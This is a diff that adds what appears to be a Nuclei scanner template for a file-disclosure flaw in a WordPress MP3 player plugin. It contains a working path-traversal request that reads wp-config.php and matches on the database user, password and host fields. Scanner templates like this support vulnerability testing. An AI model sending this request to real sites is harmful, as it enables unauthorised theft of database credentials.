@@ -1,0 +1,40 @@
+id: wp-googlemp3-lfi
+info:
+  name: WordPress Plugin CodeArt Google MP3 Player - File Disclosure Download
+  severity: critical
+  tags:
+  - wp-plugin
+  - wp
+  - wordpress
+  - lfi
+  - google-mp3-audio-player
+  - unauth
+  - disclosure
+  - vuln
+requests:
+- raw:
+  - 'GET /wp-content/plugins/google-mp3-audio-player/direct_download.php?file=../../wp-config.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - DB_USER
+    - DB_PASSWORD
+    - DB_HOST
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/octet-stream
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
